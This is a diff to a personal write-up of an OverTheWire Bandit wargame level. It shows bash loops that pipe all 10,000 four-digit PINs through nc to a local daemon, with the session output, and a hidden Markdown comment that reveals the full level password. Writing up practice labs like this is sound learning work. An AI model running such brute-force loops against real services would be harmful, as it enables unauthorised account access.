@@ -1406,4 +1406,94 @@ Goal: A daemon is listening on port 30002 and will give you the password for ban
 
 ## Solution
 
+As the problems says to brute-force attack, i write an script to do so.
+
+`crack.sh`
+
+```bash
+#! /usr/bin/bash
+
+for pin in {0000..9999}; do
+	echo "pin: $pin" >&2
+	echo "hVQ[READACTED]VXv $pin" 
+	sleep 1
+done
+```
+
+Run this command over the host using pipeline so that output of this script is the input of the daemon. 
+
+```bash
+bandit24@bandit:/tmp/tmp.BK2y7FfORg$ bash crack.sh | nc localhost 30002
+I am the pincode checker for user bandit25. Please enter the password for user bandit24 and the secret pincode on a single line, separated by a space.
+pin: 0000
+Wrong! Please enter the correct current password and pincode. Try again.
+pin: 0001
+Wrong! Please enter the correct current password and pincode. Try again.
+pin: 0002
+Wrong! Please enter the correct current password and pincode. Try again.
+pin: 0003
+Wrong! Please enter the correct current password and pincode. Try again.
+[READACTED]
+Wrong! Please enter the correct current password and pincode. Try again.
+pin: 1139
+Wrong! Please enter the correct current password and pincode. Try again.
+pin: 1140
+Wrong! Please enter the correct current password and pincode. Try again.
+pin: 1141
+Correct!
+The password of user bandit25 is SoH[READACTED]x4P
+```
+
+Got the flag.
+
+> [!tip]- More Fast approch
+> generate all the possible passwords. To do so i write this script.
+> 
+> `script.sh`
+> 
+> ```bash
+> #! /usr/bin/bash
+> 
+> for pin in {0000..9999}; do
+> 	echo "hVQ[READACTED]VXv $pin" >> passwd.txt
+> done
+> ```
+> 
+> Execute this.
+> 
+> ```bash
+> bandit24@bandit:/tmp/tmp.Gm8omI6CTy$ bash script.sh 
+> bandit24@bandit:/tmp/tmp.Gm8omI6CTy$ ls -la
+> total 376
+> -rw-rw-r--  1 bandit24 bandit24 380000 Dec  9 06:23 passwd.txt
+> -rw-rw-r--  1 bandit24 bandit24    112 Dec  9 06:23 script.sh
+> ```
+> 
+> This created a passwd.txt that contains all possible 10000 pins.  Now, pipe with deamon and get the password.
+> 
+> ```bash
+> bandit24@bandit:/tmp/tmp.Gm8omI6CTy$ cat passwd.txt | nc localhost 30002
+> I am the pincode checker for user bandit25. Please enter the password for user bandit24 and the secret pincode on a single line, separated by a space.
+> Wrong! Please enter the correct current password and pincode. Try again.
+> Wrong! Please enter the correct current password and pincode. Try again.
+> [READACTED]
+> Wrong! Please enter the correct current password and pincode. Try again.
+> Wrong! Please enter the correct current password and pincode. Try again.
+> Correct!
+> The password of user bandit25 is SoH[READACTED]x4P
+> ```
+> 
+
+%%SoHfqMOEqIX2IYKVciZxvgpR9a2Djx4P%%
+
+# Level 25 → Level 26
+Link: https://overthewire.org/wargames/bandit/bandit26.html
+
+Goal
+- [ ] Finding out what the shell for the user bandit26
+- [ ] How the shell works
+- [ ] How to break out of it.
+
+## Solution
+
 
